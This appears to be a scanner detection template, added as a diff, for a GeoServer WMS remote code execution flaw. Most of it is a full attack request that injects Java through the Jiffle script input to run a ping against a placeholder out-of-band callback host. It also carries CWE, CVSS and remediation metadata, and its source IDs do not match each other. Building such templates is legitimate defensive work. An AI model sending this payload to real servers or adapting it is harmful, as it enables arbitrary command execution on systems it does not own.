@@ -1,0 +1,99 @@
+Id:
+VulnIde: 'vuln-Tss-19028'
+Name: 'geoserver-wms-rce'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/geoserver/wms'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_9_2) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/52.0.2762.73 Safari/537.36
+      Content-Type: application/xml
+      Accept-Encoding: gzip
+      SL-CE-SUID: 3
+    PostData: |-
+      <?xml version="1.0" encoding="UTF-8"?>
+      <wps:Execute version="1.0.0" service="WPS" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns="http://www.opengis.net/wps/1.0.0" xmlns:wfs="http://www.opengis.net/wfs" xmlns:wps="http://www.opengis.net/wps/1.0.0" xmlns:ows="http://www.opengis.net/ows/1.1" xmlns:gml="http://www.opengis.net/gml" xmlns:ogc="http://www.opengis.net/ogc" xmlns:wcs="http://www.opengis.net/wcs/1.1.1" xmlns:xlink="http://www.w3.org/1999/xlink" xsi:schemaLocation="http://www.opengis.net/wps/1.0.0 http://schemas.opengis.net/wps/1.0.0/wpsAll.xsd">
+       <ows:Identifier>ras:Jiffle</ows:Identifier>
+       <wps:DataInputs>
+        <wps:Input>
+         <ows:Identifier>coverage</ows:Identifier>
+         <wps:Data>
+          <wps:ComplexData mimeType="application/arcgrid">
+           <![CDATA[ncols 720 nrows 360 xllcorner -180 yllcorner -90 cellsize 0.5 NODATA_value -9999 316]]>
+          </wps:ComplexData>
+         </wps:Data>
+        </wps:Input>
+        <wps:Input>
+         <ows:Identifier>script</ows:Identifier>
+         <wps:Data>
+          <wps:LiteralData>dest = y() - (500); // */ public class Double { public static double NaN = 0; static { try { java.io.BufferedReader reader = new java.io.BufferedReader(new java.io.InputStreamReader(java.lang.Runtime.getRuntime().exec("ping -nc 2 {{interactsh-url}}").getInputStream())); String line = null; String allLines = " - "; while ((line = reader.readLine()) != null) { allLines += line; } throw new RuntimeException(allLines);} catch (java.io.IOException e) {} }} /**</wps:LiteralData>
+         </wps:Data>
+        </wps:Input>
+        <wps:Input>
+         <ows:Identifier>outputType</ows:Identifier>
+         <wps:Data>
+          <wps:LiteralData>DOUBLE</wps:LiteralData>
+         </wps:Data>
+        </wps:Input>
+       </wps:DataInputs>
+       <wps:ResponseForm>
+        <wps:RawDataOutput mimeType="image/tiff">
+         <ows:Identifier>result</ows:Identifier>
+        </wps:RawDataOutput>
+       </wps:ResponseForm>
+      </wps:Execute>
+    Remark: 'nuclei 语料原始请求（已归一化）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: all
+    Condition: contains_any
+    Content: |-
+      dns
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】geoserver-wms-rce
+  
+  【复现要点】附件为 nuclei 格式 POC（xsssql/aid-48963），请求与匹配规则由 nuclei 模板归一化转换：请求序列 1 步，匹配规则 1 条。标签：
+  
+  【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+  【语料来源】xsssql（xsssql/aid-48963）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=148963
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: geoserver-wms-rce
+    Description: |
+      【语料描述】geoserver-wms-rce
+      
+      【复现要点】附件为 nuclei 格式 POC（xsssql/aid-48963），请求与匹配规则由 nuclei 模板归一化转换：请求序列 1 步，匹配规则 1 条。标签：
+      
+      【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+      【语料来源】xsssql（xsssql/aid-48963）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: geoserver-wms-rce
+    Description: |
+      [Corpus] geoserver-wms-rce (xsssql aid-48963). Converted from a nuclei-format POC attached to the article; 1 normalized request step(s) and 1 matcher rule(s). Tags: .
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
